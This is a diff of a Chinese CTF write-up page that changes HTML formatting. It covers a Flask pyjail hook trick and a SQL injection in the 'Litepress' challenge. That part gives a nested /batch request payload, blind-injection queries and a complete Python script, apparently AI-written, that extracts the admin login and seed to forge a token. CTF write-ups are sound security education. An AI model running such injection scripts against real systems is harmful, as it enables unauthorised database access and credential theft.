-<p>:::</p>
+<blockquote>
+<p><strong>信息</strong></p>
+<p>app.b&#x3D;app.response_class</p>
+</blockquote>
 <p>将制造响应的工厂放进app（这里主要是为了绕过字符数量的限制）</p>
-<p>:::info<br>app.c&#x3D;lambda r:app.b(app.a)</p>
-<p>:::</p>
+<blockquote>
+<p><strong>信息</strong></p>
+<p>app.c&#x3D;lambda r:app.b(app.a)</p>
+</blockquote>
 <p>定义钩子函数，并存储</p>
-<p>:::info<br>app.d&#x3D;app.after_request_funcs</p>
-<p>:::</p>
+<blockquote>
+<p><strong>信息</strong></p>
+<p>app.d&#x3D;app.after_request_funcs</p>
+</blockquote>
 <p>把钩子字典也存储进app中</p>
-<p>:::color4<br>app.d[None]&#x3D;[app.c]</p>
-<p>:::</p>
+<blockquote>
+<p><strong>提示</strong></p>
+<p>app.d[None]&#x3D;[app.c]</p>
+</blockquote>
 <p>最后将钩子函数塞进钩子字典中</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796274169396-0e84d4c3-29ae-49d5-b9e1-410271f0c3af.png"
-                      width="1440" title="" crop="0,0,1,1" id="uaee4dc3b" class="ne-image"
-                >
-
+                     data-src="/images/myctf-48.png"
+                      alt="图48"
+                ></p>
 <h3 id="pyjail2-0"><a href="#pyjail2-0" class="headerlink" title="pyjail2.0"></a>pyjail2.0</h3><p>这里应该是题目的问题，1.0的方式均可正常绕过</p>
 <h3 id="Litepress"><a href="#Litepress" class="headerlink" title="Litepress"></a>Litepress</h3><p>这里下载源码进行源码审计：</p>
 <p>这里在CatalogHandler.php里面发现了sql查询语句：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796039373578-3a89bf9a-9e1d-452e-9325-28f349f8c844.png"
-                      width="820" title="" crop="0,0,1,1" id="u7f59df1e" class="ne-image"
-                >
-
+                     data-src="/images/myctf-49.png"
+                      alt="图49"
+                ></p>
 <div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">SELECT <span class="built_in">id</span>, title FROM <span class="string">&#x27; . LP_POSTS_TABLE . &#x27;</span> WHERE <span class="built_in">id</span> NOT IN (<span class="string">&#x27; . $vj . &#x27;</span>)</span><br></pre></td></tr></table></figure></div>
 
 <p>这里表示在LP_POSTS_TABLE代表的数据库里面查询后面WHERE id NOT IN表示排除项，这里有一个$vj变量，很油困难是可以控制的传参处：</p>
 <p>这里面如果人工进行代码审计无疑是要做很久的（眼睛都看花），本身代码就已经很多很杂了，万恶的出题人还做了代码混淆（让代码变得跟答辩一样难读），这里我直接借助AI申的力量助我审计：</p>
-<p>这里我在上面看到这里有一个被调用的方法<font style="color:#DF2A3F;">get_param</font><font style="color:#000000;">这里需要确定其是否就是人为传参进来</font></p>
+<p>这里我在上面看到这里有一个被调用的方法get_param这里需要确定其是否就是人为传参进来</p>
 <div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">$vj = $v0-&gt;get_param($param);</span><br></pre></td></tr></table></figure></div>
 
 <p>这里AI申助我审计，得知其是定义在文件Request.php里面并且定义于<strong>类11</strong>中</p>
@@ -1187,25 +1175,23 @@ require 'common.php';
 <li>query：这里就是从POST的JSON中的子请求URL里面获取参数内容</li>
 <li>body：这里是是从POST请求体里面获取</li>
 </ul>
-<p>并在常量定义<font style="color:rgb(23, 23, 23);">config.php</font>中确定$v6，也就是传参参数：<strong>define(‘LP_PARAM_OMIT’, ‘<strong><strong><font style="color:#DF2A3F;">f9ee3</font></strong></strong>‘);</strong></p>
+<p>并在常量定义config.php中确定$v6，也就是传参参数：<strong>define(‘LP_PARAM_OMIT’, ‘f9ee3’);</strong></p>
 <p>这里我们主要利用query这条路来进行操作：</p>
-<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">C13::register($v0 . <span class="string">&#x27;/batch&#x27;</span>, C3::GROUP_OP, <span class="string">&#x27;perm_public&#x27;</span>, array()); </span><br><span class="line"><span class="comment"># 路由注册</span></span><br><span class="line">...</span><br><span class="line"><span class="keyword">if</span> ($v1 === $v0 . <span class="string">&#x27;/batch&#x27;</span>) &#123;          <span class="comment"># 命中 /batch 才走批处理</span></span><br><span class="line">    $vj = file_get_contents(<span class="string">&#x27;php://input&#x27;</span>);   <span class="comment"># 必须从请求体读</span></span><br><span class="line"><span class="comment">#上面$v0是常量LP_REST_PREFIX定义的/wp-json/lp/v8</span></span><br></pre></td></tr></table></figure></div>
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">C13::register($v0 . <span class="string">&#x27;/batch&#x27;</span>, C3::GROUP_OP, <span class="string">&#x27;perm_public&#x27;</span>, array());</span><br><span class="line"><span class="comment"># 路由注册</span></span><br><span class="line">...</span><br><span class="line"><span class="keyword">if</span> ($v1 === $v0 . <span class="string">&#x27;/batch&#x27;</span>) &#123;          <span class="comment"># 命中 /batch 才走批处理</span></span><br><span class="line">    $vj = file_get_contents(<span class="string">&#x27;php://input&#x27;</span>);   <span class="comment"># 必须从请求体读</span></span><br><span class="line"><span class="comment">#上面$v0是常量LP_REST_PREFIX定义的/wp-json/lp/v8</span></span><br></pre></td></tr></table></figure></div>
 
 <p>这里先进行白盒审计来构造payload形式：</p>
 <div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">$v0 = LP_REST_PREFIX;                   <span class="comment"># &#x27;/wp-json/lp/v8&#x27;</span></span><br><span class="line"><span class="keyword">if</span> (strpos($v1, $v0) === <span class="number">0</span>) &#123;           <span class="comment"># 先看是不是这个前缀</span></span><br><span class="line">    <span class="keyword">if</span> ($v1 === $v0 . <span class="string">&#x27;/batch&#x27;</span>) &#123;       <span class="comment"># 再看是不是恰好 /batch</span></span><br><span class="line">        ...批处理...</span><br><span class="line">    &#125;</span><br><span class="line">    <span class="comment"># 其他情况才走 Router</span></span><br><span class="line">    $vd = C13::<span class="keyword">match</span>($v6);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure></div>
 
 <p>这里首先是最外层的匹配：其是硬编码，必须要访问** &#x2F;wp-json&#x2F;lp&#x2F;v8&#x2F;batch  **</p>
-<hr>
 <p>这里还有至关重要的一步就是flag在哪里？这里在&#x2F;docs发现：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796051481618-9726befd-ffa6-4fc0-8a47-33958c2191e3.png"
-                      width="607" height="65" title="" crop="0,0,1,1" id="ub06a85c3" class="ne-image"
-                >
-
+                     data-src="/images/myctf-50.png"
+                      alt="图50"
+                ></p>
 <p><strong>AdminHandler.php</strong>凭证校验：</p>
-<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br></pre></td><td class="code"><pre><span class="line">public static function m9(C11 $v0)</span><br><span class="line">&#123;</span><br><span class="line">    $header = LP_TOKEN_HEADER;                       <span class="comment"># 头名字</span></span><br><span class="line">    $submitted = (string) ($v0-&gt;get_header($header) ?? <span class="string">&#x27;&#x27;</span>);</span><br><span class="line">    <span class="keyword">if</span> ($submitted === <span class="string">&#x27;&#x27;</span>) <span class="keyword">return</span> false;</span><br><span class="line"></span><br><span class="line">    $parts = explode(<span class="string">&#x27;.&#x27;</span>, $submitted);              <span class="comment"># 用点切三段</span></span><br><span class="line">    <span class="keyword">if</span> (count($parts) !== <span class="number">3</span>) <span class="keyword">return</span> false;</span><br><span class="line">    <span class="built_in">list</span>($user, $seed, $sig) = $parts;              <span class="comment"># 依次叫 user / seed / sig</span></span><br><span class="line">    ...</span><br><span class="line">    $sql = ... WHERE login = <span class="string">&#x27;$user&#x27;</span>;                <span class="comment">#账号必须能查到</span></span><br><span class="line">    <span class="keyword">if</span> (count($rows) !== <span class="number">1</span>) <span class="keyword">return</span> false;</span><br><span class="line">    <span class="keyword">if</span> (!hash_equals($rows[<span class="number">0</span>][<span class="string">&#x27;seed_d2af&#x27;</span>], $seed)) <span class="keyword">return</span> false; </span><br><span class="line">             <span class="comment">#种子必须和库里一致</span></span><br><span class="line">    $expect = substr(<span class="built_in">hash</span>(<span class="string">&#x27;sha256&#x27;</span>,</span><br><span class="line">        strtolower(trim($user)) . <span class="string">&#x27;|&#x27;</span> . $seed . <span class="string">&#x27;|&#x27;</span> . LP_SIGNATURE_SALT</span><br><span class="line">    ), <span class="number">0</span>, <span class="number">24</span>);                                       <span class="comment"># 签名公式</span></span><br><span class="line">    <span class="keyword">return</span> hash_equals($expect, $sig);               <span class="comment"># 签名必须相等</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure></div>
+<div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br></pre></td><td class="code"><pre><span class="line">public static function m9(C11 $v0)</span><br><span class="line">&#123;</span><br><span class="line">    $header = LP_TOKEN_HEADER;                       <span class="comment"># 头名字</span></span><br><span class="line">    $submitted = (string) ($v0-&gt;get_header($header) ?? <span class="string">&#x27;&#x27;</span>);</span><br><span class="line">    <span class="keyword">if</span> ($submitted === <span class="string">&#x27;&#x27;</span>) <span class="keyword">return</span> false;</span><br><span class="line"></span><br><span class="line">    $parts = explode(<span class="string">&#x27;.&#x27;</span>, $submitted);              <span class="comment"># 用点切三段</span></span><br><span class="line">    <span class="keyword">if</span> (count($parts) !== <span class="number">3</span>) <span class="keyword">return</span> false;</span><br><span class="line">    <span class="built_in">list</span>($user, $seed, $sig) = $parts;              <span class="comment"># 依次叫 user / seed / sig</span></span><br><span class="line">    ...</span><br><span class="line">    $sql = ... WHERE login = <span class="string">&#x27;$user&#x27;</span>;                <span class="comment">#账号必须能查到</span></span><br><span class="line">    <span class="keyword">if</span> (count($rows) !== <span class="number">1</span>) <span class="keyword">return</span> false;</span><br><span class="line">    <span class="keyword">if</span> (!hash_equals($rows[<span class="number">0</span>][<span class="string">&#x27;seed_d2af&#x27;</span>], $seed)) <span class="keyword">return</span> false;</span><br><span class="line">             <span class="comment">#种子必须和库里一致</span></span><br><span class="line">    $expect = substr(<span class="built_in">hash</span>(<span class="string">&#x27;sha256&#x27;</span>,</span><br><span class="line">        strtolower(trim($user)) . <span class="string">&#x27;|&#x27;</span> . $seed . <span class="string">&#x27;|&#x27;</span> . LP_SIGNATURE_SALT</span><br><span class="line">    ), <span class="number">0</span>, <span class="number">24</span>);                                       <span class="comment"># 签名公式</span></span><br><span class="line">    <span class="keyword">return</span> hash_equals($expect, $sig);               <span class="comment"># 签名必须相等</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure></div>
 
 <p>这里在结合代码审计，在** &#x2F;wp-json&#x2F;lp&#x2F;v8&#x2F;admin&#x2F;options  **</p>
 <p>存在flag，我们需要按照上面要求携带凭证去访问。</p>
@@ -1227,10 +1213,10 @@ require 'common.php';
 <div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">$origin   = $v0-&gt;getMeta(<span class="string">&#x27;origin&#x27;</span>, <span class="string">&#x27;http&#x27;</span>);          <span class="comment"># 读出 batch</span></span><br><span class="line">$mismatch = (<span class="built_in">bool</span>) $v0-&gt;getMeta(<span class="string">&#x27;route_mismatch&#x27;</span>, false);  <span class="comment"># 读出 true</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> ($origin !== <span class="string">&#x27;batch&#x27;</span> || !$mismatch || !is_string($vj)) &#123;</span><br><span class="line">    <span class="comment"># 只要有一个不满足 → 走安全分支：(int) 强转</span></span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="comment"># 三个都满足 → 走危险分支：原样拼进 SQL</span></span><br><span class="line">$sql = <span class="string">&#x27;... WHERE id NOT IN (&#x27;</span> . $vj . <span class="string">&#x27;)&#x27;</span>;</span><br></pre></td></tr></table></figure></div>
 
 <p>这里是payload的构造，需要满足上面三个条件</p>
-<p>:::success<br>来源要是 batch（套进去）</p>
-<p>路径要被改写（双斜杠）</p>
-<p>参数要是文字（别用数组）</p>
-<p>:::</p>
+<blockquote>
+<p><strong>提示</strong></p>
+<p>来源要是 batch（套进去）<br>路径要被改写（双斜杠）<br>参数要是文字（别用数组）</p>
+</blockquote>
 <div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br></pre></td><td class="code"><pre><span class="line">&#123;</span><br><span class="line">  <span class="string">&quot;requests&quot;</span>: [</span><br><span class="line">    &#123;</span><br><span class="line">      <span class="string">&quot;method&quot;</span>: <span class="string">&quot;POST&quot;</span>,</span><br><span class="line">      <span class="string">&quot;path&quot;</span>: <span class="string">&quot;/wp-json/lp/v8/batch&quot;</span>,</span><br><span class="line">      <span class="string">&quot;body&quot;</span>: &#123;</span><br><span class="line">        <span class="string">&quot;requests&quot;</span>: [</span><br><span class="line">          &#123;</span><br><span class="line">            <span class="string">&quot;method&quot;</span>: <span class="string">&quot;GET&quot;</span>,</span><br><span class="line">            <span class="string">&quot;path&quot;</span>: <span class="string">&quot;/wp-json/lp/v8//posts?f9ee3=1 AND 1=1&quot;</span></span><br><span class="line">          &#125;</span><br><span class="line">        ]</span><br><span class="line">      &#125;</span><br><span class="line">    &#125;</span><br><span class="line">  ]</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure></div>
 
 <p>获得响应：</p>
@@ -1240,18 +1226,22 @@ require 'common.php';
 <div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">define(<span class="string">&#x27;LP_ADMIN_TABLE&#x27;</span>,    <span class="string">&#x27;adm_d5d3b4&#x27;</span>);  <span class="comment"># 管理员表</span></span><br><span class="line">define(<span class="string">&#x27;LP_ADMIN_LOGIN_COL&#x27;</span>,<span class="string">&#x27;login_c7ab&#x27;</span>);  <span class="comment"># 账号列</span></span><br><span class="line">define(<span class="string">&#x27;LP_ADMIN_SEED_COL&#x27;</span>, <span class="string">&#x27;seed_d2af&#x27;</span>);   <span class="comment"># 种子列</span></span><br><span class="line">define(<span class="string">&#x27;LP_POSTS_TABLE&#x27;</span>,    <span class="string">&#x27;posts_70cc&#x27;</span>);  <span class="comment"># 文章表</span></span><br></pre></td></tr></table></figure></div>
 
 <p>这里确定表名和列名：</p>
-<p>:::success<br>“path”: “&#x2F;wp-json&#x2F;lp&#x2F;v8&#x2F;&#x2F;posts<font style="color:#DF2A3F;">?f9ee3&#x3D;</font>1 AND (SELECT unicode(substr(login_c7ab,1,1)) FROM adm_d5d3b4 LIMIT 1)&gt;96”</p>
-<p>:::</p>
+<blockquote>
+<p><strong>提示</strong></p>
+<p>“path”: “&#x2F;wp-json&#x2F;lp&#x2F;v8&#x2F;&#x2F;posts?f9ee3&#x3D;1 AND (SELECT unicode(substr(login_c7ab,1,1)) FROM adm_d5d3b4 LIMIT 1)&gt;96”</p>
+</blockquote>
 <p>这里利用substr取账号第一个字符，然后用unicode将其转化为数字，在结合前面的标识位进行判断。</p>
 <p>这里手工注入是不现实的，这里都已经清楚了大致思路了，我这里让AI神给我写个重复上述步骤的脚本。</p>
-<details class="lake-collapse"><summary id="u42e50764"><span class="ne-text">盲注脚本</span></summary><p id="ufff6ff55" class="ne-p"><span class="ne-text">import json, sys, time, urllib.request, urllib.parse</span></p><p id="u53d890b8" class="ne-p"><span class="ne-text"></span></p><p id="ua4aae47b" class="ne-p"><span class="ne-text">BASE = sys.argv[1] if len(sys.argv) &gt; 1 else &quot;</span><span class="ne-text" style="color: #DF2A3F">容器地址</span><span class="ne-text">&quot;</span></p><p id="uc3ffab41" class="ne-p"><span class="ne-text">TABLE = &quot;</span><span class="ne-text" style="color: rgb(42, 188, 191); background-clip: text; -webkit-background-clip: text; -webkit-text-fill-color: transparent; background-image: linear-gradient(90deg, rgb(42, 188, 191) 0%, rgb(56, 54, 221) 100%);">表名</span><span class="ne-text">&quot;</span></p><p id="u80281f5c" class="ne-p"><span class="ne-text">COL_LOGIN = &quot;</span><span class="ne-text" style="color: rgb(42, 188, 191); background-clip: text; -webkit-background-clip: text; -webkit-text-fill-color: transparent; background-image: linear-gradient(90deg, rgb(42, 188, 191) 0%, rgb(56, 54, 221) 100%);">账号名类名</span><span class="ne-text">&quot;</span></p><p id="ued074177" class="ne-p"><span class="ne-text">COL_SEED = &quot;</span><span class="ne-text" style="color: rgb(42, 188, 191); background-clip: text; -webkit-background-clip: text; -webkit-text-fill-color: transparent; background-image: linear-gradient(90deg, rgb(42, 188, 191) 0%, rgb(56, 54, 221) 100%);">种子列名</span><span class="ne-text">&quot;</span></p><p id="u5368ab11" class="ne-p"><span class="ne-text">TRUE_ROWS = 5   # 条件为真时 X-Total = 5，为假时 = 6</span></p><p id="uf0938f6d" class="ne-p"><span class="ne-text"></span></p><p id="uf93b70b7" class="ne-p"><span class="ne-text"></span></p><p id="ub0dc7307" class="ne-p"><span class="ne-text">def batch_x_total(path):</span></p><p id="u71341a50" class="ne-p"><span class="ne-text">    body = json.dumps({&quot;requests&quot;: [{</span></p><p id="u9382f20e" class="ne-p"><span class="ne-text">        &quot;method&quot;: &quot;POST&quot;,</span></p><p id="u40dcae57" class="ne-p"><span class="ne-text">        &quot;path&quot;: &quot;/wp-json/lp/v8/batch&quot;,</span></p><p id="u1e3da010" class="ne-p"><span class="ne-text">        &quot;body&quot;: {&quot;requests&quot;: [{&quot;method&quot;: &quot;GET&quot;, &quot;path&quot;: path}]}</span></p><p id="uc9f013ac" class="ne-p"><span class="ne-text">    }]}).encode()</span></p><p id="ubb1fcbcf" class="ne-p"><span class="ne-text">    req = urllib.request.Request(BASE + &quot;/wp-json/lp/v8/batch&quot;, data=body,</span></p><p id="ubf92e066" class="ne-p"><span class="ne-text">                                 headers={&quot;Content-Type&quot;: &quot;application/json&quot;})</span></p><p id="u8332edef" class="ne-p"><span class="ne-text">    with urllib.request.urlopen(req, timeout=20) as r:</span></p><p id="ub8c209e8" class="ne-p"><span class="ne-text">        data = json.loads(r.read().decode())</span></p><p id="u5a7d4c57" class="ne-p"><span class="ne-text">    return int(data[&quot;responses&quot;][0][&quot;body&quot;][&quot;responses&quot;][0][&quot;headers&quot;][&quot;X-Total&quot;])</span></p><p id="u383fe168" class="ne-p"><span class="ne-text"></span></p><p id="ud96b62e9" class="ne-p"><span class="ne-text"></span></p><p id="ud78e5b2b" class="ne-p"><span class="ne-text">def oracle(cond, retries=4):</span></p><p id="u73a20bef" class="ne-p"><span class="ne-text">    q = urllib.parse.urlencode({&quot;f9ee3&quot;: &quot;1 AND (&quot; + cond + &quot;)&quot;})</span></p><p id="u5dc26b25" class="ne-p"><span class="ne-text">    for _ in range(retries):</span></p><p id="u1b782414" class="ne-p"><span class="ne-text">        try:</span></p><p id="u1954573f" class="ne-p"><span class="ne-text">            n = batch_x_total(&quot;/wp-json/lp/v8//posts?&quot; + q)</span></p><p id="u204b7588" class="ne-p"><span class="ne-text">            if n in (TRUE_ROWS, 6):</span></p><p id="u0bbca398" class="ne-p"><span class="ne-text">                return n == TRUE_ROWS</span></p><p id="u0964b95e" class="ne-p"><span class="ne-text">        except Exception:</span></p><p id="u39e99b66" class="ne-p"><span class="ne-text">            pass</span></p><p id="ud91e1cf2" class="ne-p"><span class="ne-text">        time.sleep(0.3)</span></p><p id="u4f0d31b3" class="ne-p"><span class="ne-text">    raise RuntimeError(&quot;oracle failed: &quot; + cond)</span></p><p id="u14c790d3" class="ne-p"><span class="ne-text"></span></p><p id="uc2867bbd" class="ne-p"><span class="ne-text"></span></p><p id="udfc7c114" class="ne-p"><span class="ne-text">def get_length(col):</span></p><p id="u2ec21b95" class="ne-p"><span class="ne-text">    lo, hi = 0, 64</span></p><p id="u54c14d97" class="ne-p"><span class="ne-text">    while lo &lt; hi:</span></p><p id="uc1838313" class="ne-p"><span class="ne-text">        mid = (lo + hi) // 2</span></p><p id="u08f9a531" class="ne-p"><span class="ne-text">        if oracle(&quot;(SELECT length(%s) FROM %s LIMIT 1) &gt; %d&quot; % (col, TABLE, mid)):</span></p><p id="ud12c13f9" class="ne-p"><span class="ne-text">            lo = mid + 1</span></p><p id="u3932c04b" class="ne-p"><span class="ne-text">        else:</span></p><p id="u0bc0dc0b" class="ne-p"><span class="ne-text">            hi = mid</span></p><p id="u41ff1367" class="ne-p"><span class="ne-text">    return lo</span></p><p id="uc5dd9877" class="ne-p"><span class="ne-text"></span></p><p id="ubb82194d" class="ne-p"><span class="ne-text"></span></p><p id="u59a3eb50" class="ne-p"><span class="ne-text">def get_string(col, length):</span></p><p id="u9f344bcb" class="ne-p"><span class="ne-text">    out = &quot;&quot;</span></p><p id="udb08e030" class="ne-p"><span class="ne-text">    for i in range(1, length + 1):</span></p><p id="u077bc1e1" class="ne-p"><span class="ne-text">        lo, hi = 31, 127</span></p><p id="uf397d13e" class="ne-p"><span class="ne-text">        while lo &lt; hi:</span></p><p id="u865b6436" class="ne-p"><span class="ne-text">            mid = (lo + hi) // 2</span></p><p id="u8a0521f0" class="ne-p"><span class="ne-text">            if oracle(&quot;(SELECT unicode(substr(%s,%d,1)) FROM %s LIMIT 1) &gt; %d&quot; % (col, i, TABLE, mid)):</span></p><p id="ud32fd38b" class="ne-p"><span class="ne-text">                lo = mid + 1</span></p><p id="ue6534f47" class="ne-p"><span class="ne-text">            else:</span></p><p id="u860d545b" class="ne-p"><span class="ne-text">                hi = mid</span></p><p id="ub5ec8760" class="ne-p"><span class="ne-text">        out += chr(lo)</span></p><p id="ue6a0ff2d" class="ne-p"><span class="ne-text">        sys.stdout.write(chr(lo))</span></p><p id="u002f6755" class="ne-p"><span class="ne-text">        sys.stdout.flush()</span></p><p id="u16deb0f3" class="ne-p"><span class="ne-text">    print()</span></p><p id="u5946f769" class="ne-p"><span class="ne-text">    return out</span></p><p id="u16b1af50" class="ne-p"><span class="ne-text"></span></p><p id="u38d0164c" class="ne-p"><span class="ne-text"></span></p><p id="ufa1752d8" class="ne-p"><span class="ne-text">if __name__ == &quot;__main__&quot;:</span></p><p id="u5427ae19" class="ne-p"><span class="ne-text">    print(&quot;[*] target:&quot;, BASE)</span></p><p id="u06ae20f2" class="ne-p"><span class="ne-text">    print(&quot;[*] oracle self-test:&quot;, oracle(&quot;1=1&quot;), oracle(&quot;1=0&quot;))</span></p><p id="u8c7d62aa" class="ne-p"><span class="ne-text"></span></p><p id="u32cf8213" class="ne-p"><span class="ne-text">    n = get_length(COL_LOGIN)</span></p><p id="u7c0189fe" class="ne-p"><span class="ne-text">    print(&quot;[*] login length =&quot;, n)</span></p><p id="ud45e4a55" class="ne-p"><span class="ne-text">    print(&quot;[*] login = &quot;, end=&quot;&quot;)</span></p><p id="ua3ce24be" class="ne-p"><span class="ne-text">    login = get_string(COL_LOGIN, n)</span></p><p id="ua9dfa08a" class="ne-p"><span class="ne-text"></span></p><p id="ub101f4d7" class="ne-p"><span class="ne-text">    n = get_length(COL_SEED)</span></p><p id="ud5fcee58" class="ne-p"><span class="ne-text">    print(&quot;[*] seed length =&quot;, n)</span></p><p id="uf8f2b211" class="ne-p"><span class="ne-text">    print(&quot;[*] seed  = &quot;, end=&quot;&quot;)</span></p><p id="u87a76e0a" class="ne-p"><span class="ne-text">    seed = get_string(COL_SEED, n)</span></p><p id="ua8bbfb4a" class="ne-p"><span class="ne-text"></span></p><p id="u04842be3" class="ne-p"><span class="ne-text">    print(&quot;\n[+] 账号:&quot;, login)</span></p><p id="u76a3d5c1" class="ne-p"><span class="ne-text">    print(&quot;[+] 种子:&quot;, seed)</span></p><p id="u0f68a978" class="ne-p"><span class="ne-text"></span></p></details>
-<img  
+<blockquote>
+<p><strong>盲注脚本</strong></p>
+<p>import json, sys, time, urllib.request, urllib.parse<br>BASE &#x3D; sys.argv[1] if len(sys.argv) &gt; 1 else &quot;容器地址&quot;<br>TABLE &#x3D; &quot;表名&quot;<br>COL_LOGIN &#x3D; &quot;账号名类名&quot;<br>COL_SEED &#x3D; &quot;种子列名&quot;<br>TRUE_ROWS &#x3D; 5   # 条件为真时 X-Total &#x3D; 5，为假时 &#x3D; 6<br>def batch_x_total(path):<br>body &#x3D; json.dumps({&quot;requests&quot;: [{<br>&quot;method&quot;: &quot;POST&quot;,<br>&quot;path&quot;: &quot;&#x2F;wp-json&#x2F;lp&#x2F;v8&#x2F;batch&quot;,<br>&quot;body&quot;: {&quot;requests&quot;: [{&quot;method&quot;: &quot;GET&quot;, &quot;path&quot;: path}]}<br>}]}).encode()<br>req &#x3D; urllib.request.Request(BASE + &quot;&#x2F;wp-json&#x2F;lp&#x2F;v8&#x2F;batch&quot;, data&#x3D;body,<br>headers&#x3D;{&quot;Content-Type&quot;: &quot;application&#x2F;json&quot;})<br>with urllib.request.urlopen(req, timeout&#x3D;20) as r:<br>data &#x3D; json.loads(r.read().decode())<br>return int(data[&quot;responses&quot;][0][&quot;body&quot;][&quot;responses&quot;][0][&quot;headers&quot;][&quot;X-Total&quot;])<br>def oracle(cond, retries&#x3D;4):<br>q &#x3D; urllib.parse.urlencode({&quot;f9ee3&quot;: &quot;1 AND (&quot; + cond + &quot;)&quot;})<br>for _ in range(retries):<br>try:<br>n &#x3D; batch_x_total(&quot;&#x2F;wp-json&#x2F;lp&#x2F;v8&#x2F;&#x2F;posts?&quot; + q)<br>if n in (TRUE_ROWS, 6):<br>return n &#x3D;&#x3D; TRUE_ROWS<br>except Exception:<br>pass<br>time.sleep(0.3)<br>raise RuntimeError(&quot;oracle failed: &quot; + cond)<br>def get_length(col):<br>lo, hi &#x3D; 0, 64<br>while lo &lt; hi:<br>mid &#x3D; (lo + hi) &#x2F;&#x2F; 2<br>if oracle(&quot;(SELECT length(%s) FROM %s LIMIT 1) &gt; %d&quot; % (col, TABLE, mid)):<br>lo &#x3D; mid + 1<br>else:<br>hi &#x3D; mid<br>return lo<br>def get_string(col, length):<br>out &#x3D; &quot;&quot;<br>for i in range(1, length + 1):<br>lo, hi &#x3D; 31, 127<br>while lo &lt; hi:<br>mid &#x3D; (lo + hi) &#x2F;&#x2F; 2<br>if oracle(&quot;(SELECT unicode(substr(%s,%d,1)) FROM %s LIMIT 1) &gt; %d&quot; % (col, i, TABLE, mid)):<br>lo &#x3D; mid + 1<br>else:<br>hi &#x3D; mid<br>out +&#x3D; chr(lo)<br>sys.stdout.write(chr(lo))<br>sys.stdout.flush()<br>print()<br>return out<br>if <strong>name</strong> &#x3D;&#x3D; &quot;<strong>main</strong>&quot;:<br>print(&quot;[<em>] target:&quot;, BASE)<br>print(&quot;[</em>] oracle self-test:&quot;, oracle(&quot;1&#x3D;1&quot;), oracle(&quot;1&#x3D;0&quot;))<br>n &#x3D; get_length(COL_LOGIN)<br>print(&quot;[<em>] login length &#x3D;&quot;, n)<br>print(&quot;[</em>] login &#x3D; &quot;, end&#x3D;&quot;&quot;)<br>login &#x3D; get_string(COL_LOGIN, n)<br>n &#x3D; get_length(COL_SEED)<br>print(&quot;[<em>] seed length &#x3D;&quot;, n)<br>print(&quot;[</em>] seed  &#x3D; &quot;, end&#x3D;&quot;&quot;)<br>seed &#x3D; get_string(COL_SEED, n)<br>print(&quot;\n[+] 账号:&quot;, login)<br>print(&quot;[+] 种子:&quot;, seed)</p>
+</blockquote>
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796053270255-8537562a-318a-4a2f-93f9-a5551bc5fbbd.png"
